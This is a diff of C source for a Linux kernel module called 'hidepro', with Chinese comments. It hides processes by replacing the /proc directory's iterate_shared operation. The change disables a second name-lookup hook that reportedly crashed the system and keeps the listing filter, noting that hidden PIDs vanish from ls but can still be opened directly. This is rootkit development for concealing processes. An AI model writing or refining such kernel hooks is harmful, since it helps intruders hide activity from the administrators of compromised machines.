@@ -1584,10 +1584,16 @@ static int hidepro_init(void)
 	proc_fops_own->iterate_shared = my_iterate_shared;
 	proc_inode_bak->i_fop = proc_fops_own;
 
-	/* 第二层：名字解析。只改枚举的话 open("/proc/<pid>") 照样能开 */
-	if (hidepro_lookup_init(proc_inode_bak)) {
-		if (log_hits) pr_debug(DRV ": lookup hook skipped\n");
-	}
+	/* 第二层（名字解析 hook）暂停启用。
+	 *
+	 * 这一层从来没执行过：hidepro_init 一直没被调用（v7.12 才补上），
+	 * 一启用就崩 —— 实测 7.12 装完 insmod 直接重启。
+	 *
+	 * 崩溃范围只到这一层：它挂 lookup 路径，ls /proc 每次都走。
+	 * 第一层（换 iterate_shared）是纯过滤、只读遍历结果，风险小得多，
+	 * 先单独上，验证稳定后再谈第二层。
+	 *
+	 * 代价：ls 看不到 /proc/<pid>，但直接 open 仍然能开。有意的取舍。 */
 
 	p_path_put(&p);
 	if (log_hits) pr_debug(DRV ": /proc iterate_shared replaced (fops_bak=%px)\n", proc_fops_bak);
